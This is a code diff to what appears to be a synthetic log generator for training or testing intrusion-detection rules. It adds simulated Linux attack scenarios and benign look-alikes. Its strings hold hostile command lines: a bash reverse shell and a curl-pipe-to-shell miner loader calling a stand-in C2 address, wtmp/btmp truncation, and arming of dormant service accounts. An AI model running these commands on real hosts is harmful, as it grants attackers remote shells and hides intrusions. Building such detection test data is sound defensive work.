@@ -112,6 +112,11 @@ _THREATS = [
     {"event": "wip_internal_password_spray", "weight": 5},
     {"event": "wip_log_clearing",      "weight": 5},
     {"event": "wip_su_brute",          "weight": 6},
+    {"event": "wip_sudoers_nopasswd",  "weight": 5},
+    {"event": "wip_pam_backdoor",      "weight": 4},
+    {"event": "wip_wtmp_tamper",       "weight": 4},
+    {"event": "wip_account_manipulation", "weight": 4},
+    {"event": "wip_linux_killchain",   "weight": 2},
 ]
 
 
@@ -640,6 +645,55 @@ def _audit(seq, path, key, auid, comm, exe, ses, nametype="NORMAL", syscall=257)
 
 
 _SUBJ = "subj=unconfined_u:unconfined_r:unconfined_t:s0-s0:c0.c1023"
+
+
+def _audit_execve(seq, argv, auid, ses, exe=None, key="exec"):
+    """The SYSCALL/EXECVE/PROCTITLE triple auditd writes for a command (where auditd runs).
+    PROCTITLE is the argv NUL-joined and hex-encoded, as auditd stores it."""
+    if not seq.host.get("auditd"):
+        return
+    serial = random.randint(100000, 999999)
+    ppid, pid = _pid(), _pid()
+    exe = exe or argv[0]
+    comm = exe.rsplit("/", 1)[-1]
+    proctitle = chr(0).join(argv).encode().hex().upper()
+    stamp = {}
+
+    def syscall_rec(dt):
+        stamp["e"] = f"{dt.timestamp():.3f}"
+        return (f'type=SYSCALL msg=audit({stamp["e"]}:{serial}): arch=c000003e syscall=59 '
+                f'success=yes exit=0 a0=7ffc{random.randint(0, 0xffffffff):08x} '
+                f'a1=7ffc{random.randint(0, 0xffffffff):08x} a2=7ffc{random.randint(0, 0xffffffff):08x} '
+                f'a3=0 items=2 ppid={ppid} pid={pid} auid={auid} uid=0 gid=0 euid=0 suid=0 fsuid=0 '
+                f'egid=0 sgid=0 fsgid=0 tty=pts{ses % 4} ses={ses} comm="{comm}" exe="{exe}" '
+                f'{_SUBJ} key="{key}"')
+
+    def execve_rec(dt):
+        args = " ".join(f'a{i}="{a}"' for i, a in enumerate(argv))
+        e = stamp.get("e", f"{dt.timestamp():.3f}")
+        return f'type=EXECVE msg=audit({e}:{serial}): argc={len(argv)} {args}'
+
+    def proctitle_rec(dt):
+        e = stamp.get("e", f"{dt.timestamp():.3f}")
+        return f'type=PROCTITLE msg=audit({e}:{serial}): proctitle={proctitle}'
+
+    seq.add(_USER, _INFO, "audisp-syslog", syscall_rec)
+    seq.add(_USER, _INFO, "audisp-syslog", execve_rec)
+    seq.add(_USER, _INFO, "audisp-syslog", proctitle_rec)
+
+
+def _pub_ext_flow(seq, dst_ip, dst_port, app, bytes_sent, bytes_received, dur):
+    """Publish the Linux host's OUTBOUND session to an internet address on the network_flow
+    bus, so the firewall modules log it (Built+Teardown / traffic:end) and a rule can join
+    the syslog story to a flow to the same rare destination."""
+    h = seq.host
+
+    def publish(ts):
+        xfeed_publish("network_flow", {
+            "src_ip": h["ip"], "src_port": _port(), "dst_ip": dst_ip, "dst_port": dst_port,
+            "proto": "tcp", "app": app, "dst_host": dst_ip, "start_ts": ts - dur, "end_ts": ts,
+            "bytes_sent": bytes_sent, "bytes_received": bytes_received, "external": True})
+    seq.hook(publish)
 
 
 def _audit_rec(seq, rtype, body):
@@ -1345,6 +1399,7 @@ def _b_vuln_scan(config, ctx):
     for cmd in random.sample(pool, k=random.randint(3, len(pool))):
         seq.gap(0.3, 5)
         _sudo(seq, "svc_nessus", cmd)
+        _audit_execve(seq, cmd.split(), _uid("svc_nessus"), sid % 10000, cmd.split()[0], key="scan")
         seq.gap(0.1, 8)
         _sudo_end(seq)
     seq.gap(1, 5)
@@ -1724,6 +1779,27 @@ def _ptrace_notice(seq, target_cmd, agent_cmd):
     _kernel(seq, _NOTICE, f'ptrace attach of "{target_cmd}"[{tpid}] was attempted by "{agent_cmd}"[{apid}]')
 
 
+def _b_cm_sweep(config, ctx):
+    """Config management (Ansible) touching the whole estate from the automation host:
+    short publickey sessions on many servers within a few seconds. The false-positive
+    neighbour of wip_internal_ssh_scan -- same shape, but authenticated and from the known
+    control node, not bare connections from a workstation."""
+    src = _automation_host(config)
+    hosts = [h for h in _hosts(config) if h["ip"] != src]
+    if len(hosts) < 4:
+        return _b_cron(config, ctx)
+    picks = random.sample(hosts, k=min(len(hosts), random.randint(5, 10)))
+    seqs = []
+    for h in picks:
+        sq = _Seq(h)
+        pid, port = _pid(), _port()
+        sid = _ssh_open(sq, "ansible", src, "publickey", pid, port, key=_key("ansible"))
+        sq.gap(1, 6)
+        _ssh_close(sq, "ansible", src, pid, port, sid)
+        seqs.append(sq)
+    return _multi(seqs, 0.1, 2)
+
+
 def _b_ptrace_debug(config, ctx):
     """A developer attaching a debugger to a running service on an Ubuntu app server, which
     Yama refuses. The benign twin of wip_ptrace_attach: the target is the app's own
@@ -1783,6 +1859,7 @@ _BENIGN_MIX = [
     (_b_svc_password, 0.4, True),
     (_b_sftp_onboard, 0.15, True),
     (_b_ptrace_debug, 0.2, True),
+    (_b_cm_sweep, 1.5, False),
 ]
 # Generators that run only inside their schedule window.
 _WINDOWS = {_b_vuln_scan: _scan_window, _b_patch_reboot: _reboot_window}
@@ -2015,6 +2092,8 @@ def _t_cron_persistence(config, ctx):
         f"/bin/sh -c 'bash -i >& /dev/tcp/{c2}/443 0>&1'",
     ))
     _cron_run(seq, cmd)
+    _pub_ext_flow(seq, c2, random.choice((443, 8080, 53)), "ssl", random.randint(2000, 40000),
+                  random.randint(2000, 90000), random.randint(120, 1800))
     return seq.lines()
 
 
@@ -2384,6 +2463,7 @@ def _t_cryptominer(config, ctx):
     path = random.choice(("ldr.sh", "cr.sh", "x86_64", "init.sh"))
     job = f"(curl -fsSL http://{c2}/{path}||wget -q -O- http://{c2}/{path})|sh"
     _cron_run(seq, job)
+    _pub_ext_flow(seq, c2, random.choice((80, 8080)), "web", 900, random.randint(200000, 5000000), 3)
     seq.gap(5, 90)
     comm = random.choice(_MINER_COMMS)
     _kernel(seq, _WARNING, f"msr: Write to unrecognized MSR 0x1a4 by {comm} (pid: {random.randint(2000, 90000)}).")
@@ -2446,6 +2526,8 @@ def _t_suid_backdoor(config, ctx):
     _sudo_end(seq)
     seq.gap(2, 20)
     _sudo(seq, user, f"/usr/bin/chmod 4755 {stash}", tty=tty)
+    _audit_execve(seq, ["/usr/bin/chmod", "4755", stash], _uid(user), sid % 10000,
+                  "/usr/bin/chmod", key="setuid")
     _audit(seq, stash, "setuid", _uid(user), "chmod", "/usr/bin/chmod", ses=sid % 10000, syscall=268)
     _sudo_end(seq)
     seq.gap(10, 120)
@@ -2629,6 +2711,141 @@ def _t_su_brute(config, ctx):
     return seq.lines()
 
 
+def _t_sudoers_nopasswd(config, ctx):
+    """A passwordless sudo grant dropped into /etc/sudoers.d through sudo, then validated
+    with `visudo -cf`. The benign path is Ansible managing sudoers; the tell is a person
+    writing a NOPASSWD rule by hand (plus the auditd exec/create records where auditd runs)."""
+    seq, user, src, pid, port, sid, tty = _human_session(config, ctx)
+    f = "/etc/sudoers.d/" + random.choice(("90-maint", "README2", "99-ansible-x", "zz-backup"))
+    seq.gap(20, 120)
+    _sudo(seq, user, f"/usr/bin/tee {f}", tty=tty)
+    _audit_execve(seq, ["/usr/bin/tee", f], _uid(user), sid % 10000, "/usr/bin/tee", key="sudoers")
+    _audit(seq, f, "sudoers", _uid(user), "tee", "/usr/bin/tee", ses=sid % 10000, nametype="CREATE")
+    _sudo_end(seq)
+    seq.gap(2, 15)
+    _sudo(seq, user, f"/usr/sbin/visudo -cf {f}", tty=tty)
+    seq.gap(0.2, 2)
+    _sudo_end(seq)
+    seq.gap(10, 120)
+    _ssh_close(seq, user, src, pid, port, sid)
+    return seq.lines()
+
+
+def _t_pam_backdoor(config, ctx):
+    """A PAM stack file edited through sudo (an added `sufficient` line that lets any
+    password through). Nothing benign on these hosts rewrites /etc/pam.d by hand -- Ansible
+    uses templates, not an interactive tee -- so the sudo + auditd write is the record."""
+    seq, user, src, pid, port, sid, tty = _human_session(config, ctx)
+    svc = random.choice(("sshd", "common-auth", "password-auth", "sudo"))
+    f = f"/etc/pam.d/{svc}"
+    seq.gap(20, 120)
+    _sudo(seq, user, f"/usr/bin/tee -a {f}", tty=tty)
+    _audit_execve(seq, ["/usr/bin/tee", "-a", f], _uid(user), sid % 10000, "/usr/bin/tee", key="pam")
+    _audit(seq, f, "pam", _uid(user), "tee", "/usr/bin/tee", ses=sid % 10000)
+    _sudo_end(seq)
+    seq.gap(10, 120)
+    _ssh_close(seq, user, src, pid, port, sid)
+    return seq.lines()
+
+
+def _t_wtmp_tamper(config, ctx):
+    """The binary login records cleared through sudo (`truncate -s 0` on wtmp/btmp/lastlog),
+    so `last`/`lastb` no longer show the intruder's sessions. Distinct from wip_log_clearing,
+    which clears the text/journal auth logs."""
+    seq, user, src, pid, port, sid, tty = _human_session(config, ctx)
+    target = random.choice(("/var/log/wtmp", "/var/log/btmp", "/var/log/lastlog"))
+    seq.gap(20, 120)
+    _sudo(seq, user, f"/usr/bin/truncate -s 0 {target}", tty=tty)
+    _audit_execve(seq, ["/usr/bin/truncate", "-s", "0", target], _uid(user), sid % 10000,
+                  "/usr/bin/truncate", key="logtamper")
+    _audit(seq, target, "logtamper", _uid(user), "truncate", "/usr/bin/truncate", ses=sid % 10000)
+    _sudo_end(seq)
+    seq.gap(10, 120)
+    _ssh_close(seq, user, src, pid, port, sid)
+    return seq.lines()
+
+
+def _t_account_manipulation(config, ctx):
+    """A dormant or service account armed for use through sudo: given a login shell, its
+    expiry cleared, and unlocked. The benign twin only adds a service account to a group;
+    here a `nologin` account gets `/bin/bash` and its password is unlocked."""
+    seq, user, src, pid, port, sid, tty = _human_session(config, ctx)
+    target = random.choice(("svc_backup", "svc_nessus", "deploy", "postgres"))
+    seq.gap(20, 120)
+    _sudo(seq, user, f"/usr/sbin/usermod -s /bin/bash {target}", tty=tty)
+    _audit_execve(seq, ["/usr/sbin/usermod", "-s", "/bin/bash", target], _uid(user), sid % 10000,
+                  "/usr/sbin/usermod", key="acctmanip")
+    seq.add(_AUTH, _INFO, f"usermod[{_pid()}]",
+            f"change user '{target}' shell from /usr/sbin/nologin to /bin/bash")
+    _sudo_end(seq)
+    seq.gap(3, 20)
+    _sudo(seq, user, f"/usr/bin/chage -E -1 -M -1 {target}", tty=tty)
+    seq.gap(0.2, 2)
+    _sudo_end(seq)
+    if random.random() < 0.6:
+        seq.gap(3, 20)
+        _sudo(seq, user, f"/usr/bin/passwd -u {target}", tty=tty)
+        seq.gap(0.2, 2)
+        seq.add(_AUTHPRIV, _NOTICE, f"passwd[{_pid()}]",
+                f"pam_unix(passwd:chauthtok): password changed for {target}")
+        _sudo_end(seq)
+    seq.gap(10, 120)
+    _ssh_close(seq, user, src, pid, port, sid)
+    return seq.lines()
+
+
+def _t_linux_killchain(config, ctx):
+    """A full chain across feeds: an internet source brute-forces the exposed SFTP server,
+    a partner account falls and its files are pulled, the credential is reused to pivot to
+    an internal host, and a user crontab there installs a reverse shell and a miner. The
+    pivot and both C2 connections are published to the firewall feed, so a correlation rule
+    can tie the SFTP syslog, the internal SSH hop and the outbound beacons into one story."""
+    host0 = random.choice(_exposed_hosts(config))
+    src = _attacker("killchain", n=2)
+    partner = random.choice(_partners(config))
+    a = _Seq(host0)
+    fac = _sshd_fac(host0)
+    pid, port = _pid(), _port()
+    # 1. brute force on the exposed server, then the partner account falls
+    for _ in range(random.randint(3, 5)):
+        _ssh_fail(a, partner, src, pid, port)
+        a.gap(2, 6)
+    a.gap(2, 8)
+    sid0 = _ssh_open(a, partner, src, "password", pid, port)
+    a.add(fac, _INFO, f"sshd[{pid}]", f"subsystem request for sftp by user {partner}")
+    _sftp_session(a, partner, src, pid, bulk=True)
+    a.gap(30, 180)
+    # 2. pivot: the same credential reused from the SFTP server to an internal host
+    targets = [h for h in _hosts(config) if h.get("role") in ("app", "db", "ci")] or \
+        [h for h in _hosts(config) if h is not host0]
+    target = random.choice(targets)
+    b = _Seq(target)
+    pid2, port2 = _pid(), _port()
+    sid1 = _ssh_open(b, partner, host0["ip"], "password", pid2, port2)
+    b.gap(5, 40)
+    c2 = rare_external_ip()
+    # 3. user-crontab persistence with a reverse shell, then a miner loader
+    cpid = _pid()
+    for verb in ("BEGIN EDIT", "REPLACE", "END EDIT"):
+        b.add(_CRON, _INFO, f"crontab[{cpid}]", f"({partner}) {verb} ({partner})")
+        b.gap(2, 10)
+    b.gap(20, 70)
+    _cron_run(b, f"/bin/bash -c 'bash -i >& /dev/tcp/{c2}/443 0>&1'", user=partner)
+    _pub_ext_flow(b, c2, 443, "ssl", random.randint(2000, 40000), random.randint(2000, 90000),
+                  random.randint(120, 1800))
+    b.gap(30, 120)
+    _cron_run(b, f"(curl -fsSL http://{c2}/x||wget -q -O- http://{c2}/x)|sh", user=partner)
+    _pub_ext_flow(b, c2, random.choice((80, 8080)), "web", 900, random.randint(200000, 5000000), 3)
+    b.gap(5, 60)
+    comm = random.choice(_MINER_COMMS)
+    _kernel(b, _WARNING, f"msr: Write to unrecognized MSR 0x1a4 by {comm} (pid: {random.randint(2000, 90000)}).")
+    _kernel(b, _WARNING,
+            "msr: See https://git.kernel.org/pub/scm/linux/kernel/git/tip/tip.git/about for details.")
+    b.gap(20, 200)
+    _ssh_close(b, partner, host0["ip"], pid2, port2, sid1)
+    return _multi([a, b], 30, 180)
+
+
 _THREAT_FUNCS = {
     "wip_ssh_brute_force":   _t_ssh_brute_force,
     "wip_ssh_user_spray":    _t_ssh_user_spray,
@@ -2660,6 +2877,11 @@ _THREAT_FUNCS = {
     "wip_internal_password_spray": _t_internal_password_spray,
     "wip_log_clearing":      _t_log_clearing,
     "wip_su_brute":          _t_su_brute,
+    "wip_sudoers_nopasswd":  _t_sudoers_nopasswd,
+    "wip_pam_backdoor":      _t_pam_backdoor,
+    "wip_wtmp_tamper":       _t_wtmp_tamper,
+    "wip_account_manipulation": _t_account_manipulation,
+    "wip_linux_killchain":   _t_linux_killchain,
 }
 
 
